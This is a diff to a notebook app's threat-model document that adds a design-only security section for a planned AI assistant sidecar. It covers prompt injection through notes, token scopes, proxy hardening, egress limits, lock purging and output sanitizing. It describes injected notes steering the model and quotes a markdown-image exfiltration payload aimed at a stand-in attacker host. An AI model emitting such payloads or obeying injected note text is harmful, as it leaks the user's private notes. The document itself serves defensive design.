@@ -14,6 +14,8 @@ consequences for design decisions elsewhere.
 | Notebook encryption password / unlocked key (opt-in, #93) | High — loss makes an encrypted notebook unreadable; exposure of the in-memory key exposes it |
 | Git history | High — the primary recovery mechanism |
 | `state.db` | Low — rebuildable |
+| `ai-<slug>.db` (AI sidecar index, design only) | High — plaintext chunks, embeddings and question/answer text; same as the vault |
+| AI sidecar token, provider key, proxy shared secret (design only) | High — the token reads the notebook, the key spends money, the secret opens the sidecar |
 
 ## Adversaries
 
@@ -909,3 +911,32 @@ state database, the unlock cookie is per slug and is dropped with the old name).
 - Residual: EBML is shared by WebM audio and Matroska video, so the declared type decides; a video file
   uploaded as `audio/webm` plays in an `<audio>` element and nothing more.
 - Resource exhaustion: client caps of 30 minutes and 25 MiB; server 50 MiB per file and the quota.
+
+## AI assistant sidecar (design only, #237/#238)
+
+Not built; this records the boundaries the design requires (sections 5.1 and 11 of the AI assistant design doc, ADR 0016).
+
+- **Note content is untrusted input to a model (prompt injection).** Any note, including an imported or clipped one, can carry instructions. Retrieved chunks are wrapped in delimiters and declared data, instructions inside them are never followed, and the model has no tools, no network and no way to start runs. The blast radius is one markdown file under `ai/` that the user sees before clicking Save. The model never supplies a path: the sidecar derives it and the token scope enforces it again on the normalized path (the qualifier fix shipped with ADR 0008).
+- **Sidecar token scope.** One bearer token per notebook with exactly `note:read`, `tree:read`, `search:read` and `note:write:ai/*`. Revoke is a soft revoke through the token delete endpoint; there is no rotate, so mint, switch, revoke.
+- **Browser hop.** The browser reaches the sidecar only through a noteroot proxy route (session and CSRF checks apply). The sidecar listens on loopback or a unix socket and rejects requests without the shared-secret header; otherwise any web page could fire a cross-origin POST at it and spend the provider budget.
+- **Credentials.** The provider key lives only in the sidecar environment, never in noteroot, `ai.db` or logs. The webhook and proxy secrets follow the same rule. `Authorization` goes only to the configured noteroot origin.
+- **Egress.** Only the provider host, the embedder and noteroot (an allowlist for deployments). The embedder URL defaults to loopback or a unix socket, because indexing sends every indexed note to it, not 12 chunks. A non-loopback embedder needs an explicit opt-in setting, a startup warning that the whole vault is sent there, and is shown in health and the panel. Generation sends the question plus up to 12 retrieved chunks to the provider. There is no default generation provider: with `[ai.provider]` absent there is no generation and no outbound call. A cloud provider needs an explicit per-notebook opt-in recorded by the owner. Which notebooks may send chunks, and the provider's retention and training terms, are an open owner decision (provisional, ADR 0016). Sensitive folders belong in `ignore`. Logs carry ids and lengths, never question or note text.
+- **Content locks (note, folder, notebook; #91, #363, #372).** A token gets 423 per path while the notebook stays open, and a lock can appear after a note was indexed. The sidecar purges a path from `ai.db` immediately (chunks, vectors, cached text, and `run` rows citing it) on any 423, 403 or 404 read; a notebook-wide 423 purges the notebook. Before a prompt is built, and before a citation or a save, every selected chunk's note is revalidated through the API (read succeeds, not locked); a failure drops and purges the chunk. If noteroot is unreachable, chat refuses to answer from the index. Locked text never reaches the provider and is never laundered into `ai/`. Acceptance tests per lock level (notebook, folder, note): lock after indexing, then assert no chunk is returned and `ai.db` holds no row for it within one request, independent of the sweep (tickets #240, #241).
+- **Encrypted notebooks fail closed.** noteroot decides, not the sidecar: a token labelled for AI cannot be minted for an encrypted or redacted notebook, and the indexer refuses any notebook whose listing is flagged encrypted. Only notebooks the owner enables explicitly are indexed (allowlist, default none). A missing or unknown `encrypted` flag counts as encrypted and the sidecar refuses to index (test: `flag missing = refuse`, #240); indexing needs both the noteroot signal and an AI-labelled token, which are noteroot work to land before any indexing phase (#239/#240). Turning encryption or a lock on later purges that notebook from `ai.db`.
+- **Model output is untrusted.** An injected note can make the answer carry `![](https://attacker/?d=...)`, links or HTML. Output is rendered through the sanitizing markdown renderer: no remote images or auto-loaded links, raw HTML stripped, external links `rel="noreferrer noopener"`. Citations are kept only for notes in the retrieved set and that still exist. Saved frontmatter is built by sidecar code from validated fields with a YAML encoder (tests for newline, `---` and `:` in the question), never from model text, and noteroot validates it server-side on `ai/` writes (#239).
+- **Proxy hop hardening.** Fixed route allowlist `/n/{slug}/ai/*` for a configured slug, mapped to fixed sidecar routes; `/hook` is never reachable from the browser. The proxy strips Cookie, Authorization, forward-auth identity headers and any client-supplied secret header, adds only the shared secret (constant-time compare) and the request id, forces the response `Content-Type` to `text/event-stream` or `application/json` (anything else is refused), sets `X-Content-Type-Options: nosniff`, drops `Set-Cookie` and keeps noteroot's CSP. Unix socket mode 0600 in a 0700 directory, or loopback; a non-loopback bind is refused at startup. Per-session rate limit on `POST /chat`, plus body-size and time caps. The webhook handler verifies HMAC over the raw body in constant time with a body size cap.
+- **Unreviewed AI text.** A note carrying `source: ai` or the tag `ai-unreviewed` is never indexed inside `ai/`, and outside `ai/` only after Mark reviewed removes both. Moving a note out of `ai/` strips neither, so the indexer ignores it until reviewed; otherwise poisoned text would be indexed and cited as the user's own.
+- **Token lifetime.** AI-labelled tokens carry a mandatory expiry; revoke on decommission (soft revoke, no rotate).
+
+Data held by the sidecar (design only):
+
+| Item | Where | Sensitivity | Retention and deletion |
+|---|---|---|---|
+| `ai-<slug>.db`: chunks, embeddings, cached text | sidecar directory outside the vault, file mode 0600 in a 0700 directory | Same as note content; embeddings count as content | Purged per path on 423/403/404 and per notebook on a notebook-wide lock or when the owner disables the notebook; a documented delete command removes the file. Never exported or backed up by noteroot; a backup of the sidecar directory is plaintext |
+| `run` rows: question and answer text, retrieved ids and etags | `ai-<slug>.db` | Same as note content | 90 days, covering text and not only ids; deleted with a purge of any path they cite |
+| `ledger` | `ai-<slug>.db` | Low (counts and cost, no text) | Indefinite |
+| Sidecar token | sidecar environment or 0600 file | High | Mandatory expiry; soft revoke on decommission |
+| Provider key | sidecar environment only | High | Never in noteroot, `ai.db` or logs; rotate at the provider |
+| Proxy shared secret, webhook secret | noteroot config and sidecar environment | High | Same rule as the key; rotate by replacing both ends |
+
+Status: all of the above is provisional until the owner decides (ADR 0016).
